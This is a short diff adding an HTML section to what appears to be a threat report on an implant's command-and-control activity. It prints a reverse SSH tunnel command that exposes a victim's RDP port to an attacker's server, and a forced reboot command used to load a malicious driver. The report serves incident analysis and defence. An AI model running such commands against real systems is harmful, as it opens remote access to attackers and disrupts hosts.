@@ -1,0 +1,5 @@
+<article><h2>Command and control</h2>
+<p>The implant exposed the victim's RDP port to the attacker's VPS through a reverse SSH tunnel:</p>
+<pre>ssh.exe -N -R 13389:127.0.0.1:3389 tunnel@192.0.2.44</pre>
+<p>Later the host was rebooted at once with <code>shutdown /r /f /t 0</code> to load a malicious driver.</p>
+</article>
